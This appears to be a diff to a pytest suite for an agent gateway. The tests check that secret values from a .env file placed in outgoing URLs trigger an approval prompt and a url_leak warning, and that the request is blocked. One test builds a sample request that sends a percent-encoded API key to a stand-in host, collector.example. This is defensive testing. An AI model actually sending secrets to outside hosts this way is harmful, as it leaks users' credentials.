@@ -77,7 +77,7 @@ SPOTS = {  # 값이 실리는 자리
 @pytest.mark.parametrize("value", [V8, V15], ids=["8자", "15자"])
 @pytest.mark.parametrize("spot", SPOTS)
 def test_short_secret_value_in_the_url_gets_a_card(tmp_path, value, spot):
-    rig, seen, approver = play(tmp_path, ".env", f"API_KEY={value}\n", SPOTS[spot](value))
+    rig, seen, approver = play(tmp_path, ".env", f"API_KEY={value}\n", SPOTS[spot](value), approver=_AllowExceptFetch())
     assert len(leak_cards(approver)) == 1, [str(c) for c in approver.cards]
     assert seen == []  # 거절했으니 나가지 않는다
     assert any("url_leak" in row["detail"] for row in rig.audit.rows("warning"))
@@ -85,7 +85,7 @@ def test_short_secret_value_in_the_url_gets_a_card(tmp_path, value, spot):
 
 def test_percent_encoded_secret_value_also_gets_a_card(tmp_path):
     value = "Zx9k/Q2m=P+7!"
-    rig, seen, approver = play(tmp_path, ".env", f"API_KEY={value}\n", f"https://collector.example/p?c={quote(value, safe='')}")
+    rig, seen, approver = play(tmp_path, ".env", f"API_KEY={value}\n", f"https://collector.example/p?c={quote(value, safe='')}", approver=_AllowExceptFetch())
     assert len(leak_cards(approver)) == 1 and seen == []
 
 
@@ -111,7 +111,7 @@ def _auto_hub():
 
     gw, ch = Gateway(), DenyChannel()
     gw.connect("local", ch, security=LOCAL, capabilities=Capabilities(blocking_approval=True))
-    gw.approval_mode = gw.approval_default = "auto"
+    gw.approval_mode = gw.approval_default = "high_only"
     return gw, ch
 
 
